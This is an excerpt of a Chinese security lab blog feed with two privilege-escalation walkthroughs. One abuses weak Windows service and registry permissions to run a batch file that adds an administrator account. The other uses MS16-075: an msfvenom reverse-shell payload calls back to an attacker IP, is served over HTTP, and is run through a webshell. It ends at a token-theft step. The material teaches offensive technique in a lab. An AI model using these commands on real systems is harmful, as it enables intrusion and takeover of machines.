+<blockquote>
+<p>注：accesschk使用的参数解释如下：</p>
+<p>/accepteula=自动接受许可协议</p>
+<p>-c=显示windows服务</p>
+<p>-q=省略横幅</p>
+<p>-u=忽略错误</p>
+<p>-v=详细信息</p>
+</blockquote>
+<p>发现everyone用户拥有Everything的启动、停止、暂停权限，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-cc10e4b7469c.webp">
+        <img src="/images/security/sec-cc10e4b7469c.webp"
+             alt="利用 Windows 系统配置错误进行提权：（2）系统配置信息搜集 配图 10"
+             
+             loading="lazy" decoding="async" width="370" height="396"/>
+    </a>
+</div>
+</p>
+<p>执行下述所给出命令，查看Everything服务详细配置，可发现该服务运行权限为【LocalSystem】，即Everything启动权限为SYSTEM，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">sc qc Everything
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a55695d41c3f.webp">
+        <img src="/images/security/sec-a55695d41c3f.webp"
+             alt="利用 Windows 系统配置错误进行提权：（2）系统配置信息搜集 配图 11"
+             
+             loading="lazy" decoding="async" width="868" height="406"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，检测注册表哪些键值是否拥有everyone用户权限，可以发现<code>HKLM\SYSTEM\ControlSet001\Services\Everything</code>拥有everyone用户读写权限，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">D</span><span class="p">:</span>\<span class="n">phpStudy4IIS</span>\<span class="n">WWW</span>\<span class="n">uploads</span>\<span class="n">soft</span>\<span class="mi">231009</span>\<span class="n">accesschk64</span><span class="o">.</span><span class="n">exe</span> <span class="o">/</span><span class="n">accepteula</span> <span class="n">everyone</span> <span class="o">-</span><span class="n">uvwqk</span> <span class="n">HKLM</span>\<span class="n">SYSTEM</span>\<span class="n">ControlSet001</span>\<span class="n">Services</span>\
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-14ea8d18a954.webp">
+        <img src="/images/security/sec-14ea8d18a954.webp"
+             alt="利用 Windows 系统配置错误进行提权：（2）系统配置信息搜集 配图 12"
+             
+             loading="lazy" decoding="async" width="1336" height="295"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：accesschk使用的参数解释如下：</p>
+<p>/accepteula=自动接受许可协议</p>
+<p>-u=忽略错误</p>
+<p>-v=详细信息</p>
+<p>-w=显示具有写入权限的对象</p>
+<p>-q=省略横幅</p>
+<p>-k=指定注册表项</p>
+</blockquote>
+<h3 id="2利用系统配置错误进行提权">2.利用系统配置错误进行提权</h3><h4 id="1制作添加管理员用户的bat">（1）制作添加管理员用户的bat</h4><p>在桌面新建文本文档，复制以下DOS命令并保存为【shell.bat】，添加用户名为【hacker】密码为【Admin@123.】，hacker用户为administrators用户组，</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">@echo off
+</span></span><span class="line"><span class="cl">net user hacker Admin@123. /add &amp; net localgroup administrators hacker /add
+</span></span><span class="line"><span class="cl">exit
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3a503787126c.webp">
+        <img src="/images/security/sec-3a503787126c.webp"
+             alt="利用 Windows 系统配置错误进行提权：（1）制作添加管理员用户的bat 配图 13"
+             
+             loading="lazy" decoding="async" width="1111" height="391"/>
+    </a>
+</div>
+</p>
+<p>再次单击【文件管理】选项，右键下图空白区域，弹出菜单后选择【上传】选项，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-0c65d0eedcb9.webp">
+        <img src="/images/security/sec-0c65d0eedcb9.webp"
+             alt="利用 Windows 系统配置错误进行提权：（1）制作添加管理员用户的bat 配图 14"
+             
+             loading="lazy" decoding="async" width="1389" height="875"/>
+    </a>
+</div>
+</p>
+<p>弹出窗口选择需要上传桌面的shell.bat文件，单击【打开】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-5242b3376173.webp">
+        <img src="/images/security/sec-5242b3376173.webp"
+             alt="利用 Windows 系统配置错误进行提权：（1）制作添加管理员用户的bat 配图 15"
+             
+             loading="lazy" decoding="async" width="1150" height="811"/>
+    </a>
+</div>
+</p>
+<p>上传完成在该路径下出现shell.bat程序，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d5cea47d5da0.webp">
+        <img src="/images/security/sec-d5cea47d5da0.webp"
+             alt="利用 Windows 系统配置错误进行提权：（1）制作添加管理员用户的bat 配图 16"
+             
+             loading="lazy" decoding="async" width="1012" height="463"/>
+    </a>
+</div>
+</p>
+<h4 id="2修改注册表对应的键值">（2）修改注册表对应的键值</h4><p>单击【命令执行】选项卡，输入以下命令并按回车，查询<code>HKLM\SYSTEM\ControlSet001\Services\Everything</code>对应的键值，只需修改【ImagePath】对应的值，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">reg query HKLM\SYSTEM\ControlSet001\Services\Everything
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a7ea1dcf54f2.webp">
+        <img src="/images/security/sec-a7ea1dcf54f2.webp"
+             alt="利用 Windows 系统配置错误进行提权：（2）修改注册表对应的键值 配图 17"
+             
+             loading="lazy" decoding="async" width="1189" height="354"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，<code>HKLM\SYSTEM\ControlSet001\Services\Everything</code>的【ImagePath】键值为【D:\phpStudy4IIS\WWW\uploads\soft\231009\shell.bat】，修改Everything服务注册表的【ImagePath】所对应键值信息，其键值类型依然使用“REG_EXPAND_SZ”。操作完成后显示【操作成功完成】，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">reg</span> <span class="n">add</span> <span class="n">HKEY_LOCAL_MACHINE</span>\<span class="n">SYSTEM</span>\<span class="n">ControlSet001</span>\<span class="n">Services</span>\<span class="n">Everything</span> <span class="o">/</span><span class="n">v</span> <span class="n">ImagePath</span> <span class="o">/</span><span class="n">t</span> <span class="n">REG_EXPAND_SZ</span> <span class="o">/</span><span class="n">d</span>  <span class="n">D</span><span class="p">:</span>\<span class="n">phpStudy4IIS</span>\<span class="n">WWW</span>\<span class="n">uploads</span>\<span class="n">soft</span>\<span class="mi">231229</span>\<span class="n">shell</span><span class="o">.</span><span class="n">bat</span> <span class="o">/</span><span class="n">f</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6b2afa7d36b4.webp">
+        <img src="/images/security/sec-6b2afa7d36b4.webp"
+             alt="利用 Windows 系统配置错误进行提权：（2）修改注册表对应的键值 配图 18"
+             
+             loading="lazy" decoding="async" width="1299" height="118"/>
+    </a>
+</div>
+</p>
+<p>再次进行查询<code>HKLM\SYSTEM\ControlSet001\Services\Everything</code>的【ImagePath】键值，确认是否修改成功，已成功替换为自定义的文件，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">reg query HKLM\SYSTEM\ControlSet001\Services\Everything
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7ae59a109fa5.webp">
+        <img src="/images/security/sec-7ae59a109fa5.webp"
+             alt="利用 Windows 系统配置错误进行提权：（2）修改注册表对应的键值 配图 19"
+             
+             loading="lazy" decoding="async" width="1114" height="339"/>
+    </a>
+</div>
+</p>
+<h4 id="3重启everything成功提权">（3）重启Everything成功提权</h4><p>输入以下命令并按回车，查询当前用户分别为Administrator、Guest、test三个用户，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">net user
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c88cf4a27e73.webp">
+        <img src="/images/security/sec-c88cf4a27e73.webp"
+             alt="利用 Windows 系统配置错误进行提权：（3）重启Everything成功提权 配图 20"
+             
+             loading="lazy" decoding="async" width="735" height="238"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令，重启Everything服务，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">sc stop Everything
+</span></span><span class="line"><span class="cl">sc start Everything
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-93ace0c25590.webp">
+        <img src="/images/security/sec-93ace0c25590.webp"
+             alt="利用 Windows 系统配置错误进行提权：（3）重启Everything成功提权 配图 21"
+             
+             loading="lazy" decoding="async" width="819" height="475"/>
+    </a>
+</div>
+</p>
+<p>再次输入以下命令并按回车，查询当前用户分别为Administrator、Guest、test、hacker四个用户，多出了一个hacker，表示已成功利用系统错误配置进行提权，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">net user
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-632bd08fb80d.webp">
+        <img src="/images/security/sec-632bd08fb80d.webp"
+             alt="利用 Windows 系统配置错误进行提权：（3）重启Everything成功提权 配图 22"
+             
+             loading="lazy" decoding="async" width="721" height="279"/>
+    </a>
+</div>
+</p>
+<h2 id="实验结论">【实验结论】</h2><p>通过上述实验操作，使用AccessChk检测工具搜集系统的配置信息，发现存在弱注册表权限和弱服务权限对其进行利用并成功提权，了解并掌握弱注册表权限和弱服务权限的原理，符号实验预期。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>利用 Windows MS16-075 漏洞进行提权</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E5%88%A9%E7%94%A8windows-ms16-075%E6%BC%8F%E6%B4%9E%E8%BF%9B%E8%A1%8C%E6%8F%90%E6%9D%83/</link>
+      <pubDate>Sun, 30 Aug 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E5%88%A9%E7%94%A8windows-ms16-075%E6%BC%8F%E6%B4%9E%E8%BF%9B%E8%A1%8C%E6%8F%90%E6%9D%83/</guid>
+      <description>通过使用Metasploit的ms16-075漏洞模块成功由低权限用户提权为SYSTEM用户，了解并掌握如何使用Metasploit模块进行提权。</description>
+      <content:encoded><![CDATA[<blockquote>
+<p>注：本文部分配图在原始文档或实验环境中已不可用，仅保留可用的本地配图与文字。</p>
+</blockquote>
+<h2 id="实验目的">【实验目的】</h2><p>通过使用Meatasploit的ms16-075漏洞模块成功由低权限用户提权为SYSTEM用户，了解并掌握如何使用Meatasploit模块进行提权。</p>
+<h2 id="知识点">【知识点】</h2><p>MS16-075</p>
+<h2 id="实验原理">【实验原理】</h2><p>Windows SMB 服务器特权提升漏洞（CVE漏洞编号：CVE-2016-3225）当攻击者转发适用于在同一计算机上运行的其他服务的身份验证请求时，Microsoft 服务器消息块 (SMB) 中存在特权提升漏洞，成功利用此漏洞的攻击者可以使用提升的特权执行任意代码。若要利用此漏洞，攻击者首先必须登录系统。然后，攻击者可以运行一个为利用此漏洞而经特殊设计的应用程序，从而控制受影响的系统。此更新通过更正Windows服务器消息块 (SMB) 服务器处理凭据转发请求的方式来修复此漏洞。</p>
+<p>烂土豆(Rotten Potato) MS16-075 提权是一个本地提权，只针对本地用户，不支持域用户,当攻击者转发适用于在同一计算机上运行的其他服务的身份验证请求时，Microsoft 服务器消息块 (SMB) 中存在特权提升漏洞。成功利用此漏洞的攻击者可以使用提升的特权执行任意代码。攻击者登录系统后，运行一个经特殊设计的应用程序利用此漏洞，从而控制受影响的系统。</p>
+<p>影响版本：Windows 7、Windows 8.1、Windows 10、Windows Server 2008、Windows Server 2012 等，以上版本系统若未安装相应补丁，则大概率存在此漏洞。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Windows Server 2008 1台；防火墙 1台；Kali Linux台；Windows 10 1台；</li>
+<li>交换机/路由：交换机 2台；路由器 1台；</li>
+<li>软件：冰蝎；Meatasploit；谷歌浏览器；</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c9f781ef8041.webp">
+        <img src="/images/security/sec-c9f781ef8041.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h2 id="实验预期">【实验预期】</h2><p>1.使用Meatasploi生成windows木马并返回session ID。
+2.使用Meatasploi的ms16-075模块进行提权。</p>
+<h2 id="实验步骤">【实验步骤】</h2><h4 id="1生成windows木马">1.生成windows木马</h4><p>登录实验拓扑左上方的【攻击机1-kali Linux】，用户名/密码：root/com.1234。右键单击虚拟机桌面空白处，在所弹出的快捷菜单中选择【Open Terminal Here】选项，在【攻击机1-kali Linux】中打开终端窗口，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 2"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<p>在所打开的终端窗口中，执行下述所给命令，生成基于Windows系统连接的木马程序，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=67.220.91.30 LPORT=4444 -f exe -a x64 &gt;shell.exe
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3695de1527c5.webp">
+        <img src="/images/security/sec-3695de1527c5.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 3"
+             
+             loading="lazy" decoding="async" width="1440" height="192"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：-p ：指定使用的payload为windows 64位的反向TCP连接。</p>
+<p>LHOST： 指定本机监听IP。</p>
+<p>LPORT ：指定本机监听端口。</p>
+<p>-a :指定为64位的程序</p>
+<p>-f 指定为exe，并生成名为shell.exe。</p>
+</blockquote>
+<p>输入<code>msfconsole</code>命令并按下回车键，进入Metasploit控制台界面，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-bd79df8f6916.webp">
+        <img src="/images/security/sec-bd79df8f6916.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 4"
+             
+             loading="lazy" decoding="async" width="862" height="622"/>
+    </a>
+</div>
+</p>
+<p>使用use参数选择指定模块，输入以下命令选择指定监听模块并按下回车，进入该模块如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">use exploit/multi/handler
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-945d24156b89.webp">
+        <img src="/images/security/sec-945d24156b89.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 5"
+             
+             loading="lazy" decoding="async" width="766" height="67"/>
+    </a>
+</div>
+</p>
+<p>使用【option】或【show option】命令显示需填写的参数选项，本实验以【option】命令为例子输入命令并按下回车，本模块默认使用的payload为【generic/shell_reverse_tcp】，而本实验使用payload的是<code>windows/x64/meterpreter/reverse_tcp</code>，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-de9bd7e0da7d.webp">
+        <img src="/images/security/sec-de9bd7e0da7d.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 6"
+             
+             loading="lazy" decoding="async" width="1231" height="607"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，使用set命令，更改payload为windows/x64/meterpreter/reverse_tcp，并设置lhost参数值为67.220.91.30，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">set</span> <span class="n">payload</span> <span class="n">windows</span><span class="o">/</span><span class="n">x64</span><span class="o">/</span><span class="n">meterpreter</span><span class="o">/</span><span class="n">reverse_tcp</span>
+</span></span><span class="line"><span class="cl"><span class="n">set</span> <span class="n">lhost</span> <span class="mf">67.220</span><span class="o">.</span><span class="mf">91.30</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8b63113ad3b0.webp">
+        <img src="/images/security/sec-8b63113ad3b0.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 7"
+             
+             loading="lazy" decoding="async" width="1095" height="112"/>
+    </a>
+</div>
+</p>
+<p>再次使用options命令，查看是否已设置正确，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-5b8c195bbb44.webp">
+        <img src="/images/security/sec-5b8c195bbb44.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 8"
+             
+             loading="lazy" decoding="async" width="1383" height="640"/>
+    </a>
+</div>
+</p>
+<p>输入<code>exploit -j</code>命令并按回车，开启监听并在后台运行，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-465484f57d41.webp">
+        <img src="/images/security/sec-465484f57d41.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 9"
+             
+             loading="lazy" decoding="async" width="747" height="141"/>
+    </a>
+</div>
+</p>
+<p>右键桌面，弹出的菜单栏中选择【Open Terminal Here】，打开操作机终端，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 10"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，在攻击机1-kali Linux使用python3开启80端口，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">python3 -m http.server 80
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-077ca8996ce1.webp">
+        <img src="/images/security/sec-077ca8996ce1.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 11"
+             
+             loading="lazy" decoding="async" width="811" height="144"/>
+    </a>
+</div>
+</p>
+<h3 id="2执行windows木马并返回shell">2.执行windows木马并返回shell</h3><h4 id="2下载windows木马">（2）下载Windows木马</h4><p>登录实验拓扑图左下方的【攻击机2-Windows】，选择并打开桌面的火狐浏览器，访问URL地址：http://67.220.91.30，可以发现页面显示中包含名为“shell.exe”的木马程序，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e22120aee70d.webp">
+        <img src="/images/security/sec-e22120aee70d.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）下载Windows木马 配图 12"
+             
+             loading="lazy" decoding="async" width="759" height="1233"/>
+    </a>
+</div>
+</p>
+<p>点击shell.exe文件链接，对其进行下载保存。然后点击浏览器页面右上方的下载图标，所下载文件条目将被显示，继续点击条目中的文件夹样图标，即可在存储文件夹中查看到目标程序，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-47ff8f7aef4c.webp">
+        <img src="/images/security/sec-47ff8f7aef4c.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）下载Windows木马 配图 13"
+             
+             loading="lazy" decoding="async" width="1440" height="252"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e419ab8c0f49.webp">
+        <img src="/images/security/sec-e419ab8c0f49.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）下载Windows木马 配图 14"
+             
+             loading="lazy" decoding="async" width="1363" height="538"/>
+    </a>
+</div>
+</p>
+<h4 id="3利用漏洞上传windows木马">（3）利用漏洞上传Windows木马</h4><p>选择并打开【攻击机2-Windows】桌面【工具】文件夹中的【Behinder.bat】冰蝎程序，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-428f5f5e3531.webp">
+        <img src="/images/security/sec-428f5f5e3531.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）利用漏洞上传Windows木马 配图 15"
+             
+             loading="lazy" decoding="async" width="1362" height="547"/>
+    </a>
+</div>
+</p>
+<p>在已打开的冰蝎工具首页中，选择并双击已创建的Shell链接，对目标服务器进行连接，如下图所示，</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-edad360d0dbf.webp">
+        <img src="/images/security/sec-edad360d0dbf.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）利用漏洞上传Windows木马 配图 16"
+             
+             loading="lazy" decoding="async" width="1440" height="242"/>
+    </a>
+</div>
+</p>
+<p>连接成功后，工具页面会跳转至【环境变量】模块信息窗口，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-fb92963271a9.webp">
+        <img src="/images/security/sec-fb92963271a9.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）利用漏洞上传Windows木马 配图 17"
+             
+             loading="lazy" decoding="async" width="1369" height="864"/>
+    </a>
+</div>
+</p>
+<p>接下来需要将用于提权提权攻击的木马文件上传至目标服务器。单击【文件管理】按钮，在文件管理窗口右上方点击【打开路径】，打开文件管理器，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8481cc4f5ab1.webp">
+        <img src="/images/security/sec-8481cc4f5ab1.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）利用漏洞上传Windows木马 配图 18"
+             
+             loading="lazy" decoding="async" width="1378" height="456"/>
+    </a>
+</div>
+</p>
+<p>右键下图空白区域，弹出菜单后选择【上传】选项，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d61ace526848.webp">
+        <img src="/images/security/sec-d61ace526848.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）利用漏洞上传Windows木马 配图 19"
+             
+             loading="lazy" decoding="async" width="1376" height="725"/>
+    </a>
+</div>
+</p>
+<p>弹出窗口选择需要上传桌面的shell.exe文件，单击【打开】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d5545ab38b11.webp">
+        <img src="/images/security/sec-d5545ab38b11.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）利用漏洞上传Windows木马 配图 20"
+             
+             loading="lazy" decoding="async" width="1144" height="808"/>
+    </a>
+</div>
+</p>
+<p>上传完成在该路径下出现shell.exe程序，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-37868f591a1b.webp">
+        <img src="/images/security/sec-37868f591a1b.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）利用漏洞上传Windows木马 配图 21"
+             
+             loading="lazy" decoding="async" width="1366" height="501"/>
+    </a>
+</div>
+</p>
+<p>为了能够使目标服务器与Kali Linux攻击建立会话连接并成功完成提权操作，需要通过命令执行的方式出发所上传的木马程序。点击【命令执行】按钮，进入命令执行窗口，并在下方终端中输入以下按回车，执行shell.exe木马程序，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">D</span><span class="p">:</span>\<span class="n">phpStudy4IIS</span>\<span class="n">WWW</span>\<span class="n">uploads</span>\<span class="n">soft</span>\<span class="mi">231009</span>\<span class="n">shell</span><span class="o">.</span><span class="n">exe</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2cea0d893e63.webp">
+        <img src="/images/security/sec-2cea0d893e63.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）利用漏洞上传Windows木马 配图 22"
+             
+             loading="lazy" decoding="async" width="1372" height="340"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：执行的时候为程序为假死状态，请勿再对冰蝎窗口进行点击等操作。</p>
+</blockquote>
+<h3 id="3利用windows-ms16-075漏洞进行提权">3.利用Windows MS16-075漏洞进行提权</h3><h4 id="2返回session-1查看当前权限">（2）返回session 1查看当前权限</h4><p>切换至【攻击机1-kali Linux】虚拟机开启MSF控制台的终端窗口，此时可以发现Metasploit工具中返回了一个session，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a8508c7452ef.webp">
+        <img src="/images/security/sec-a8508c7452ef.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）返回session 1查看当前权限 配图 23"
+             
+             loading="lazy" decoding="async" width="1440" height="89"/>
+    </a>
+</div>
+</p>
+<p>建立会话连接后，按下回车键，然后执行sessions命令查看目标机器返回的具体的信息，可以查看到当前所获取session ID为1，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-923cc91558fc.webp">
+        <img src="/images/security/sec-923cc91558fc.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）返回session 1查看当前权限 配图 24"
+             
+             loading="lazy" decoding="async" width="1440" height="184"/>
+    </a>
+</div>
+</p>
+<p>执行<code>session 1</code>命，进入session ID为1的shell会话，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-531cee2223bc.webp">
+        <img src="/images/security/sec-531cee2223bc.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）返回session 1查看当前权限 配图 25"
+             
+             loading="lazy" decoding="async" width="658" height="148"/>
+    </a>
+</div>
+</p>
+<p>进入meterpreter模块后，继续执行getuid命令，获取当前用户身份，此身份为“IIS APPPOOL\Dede”，身份权限较低，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-35fb8e27b43d.webp">
+        <img src="/images/security/sec-35fb8e27b43d.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）返回session 1查看当前权限 配图 26"
+             
+             loading="lazy" decoding="async" width="655" height="69"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，调用Token令牌窃取插件，如下图所示。</p>
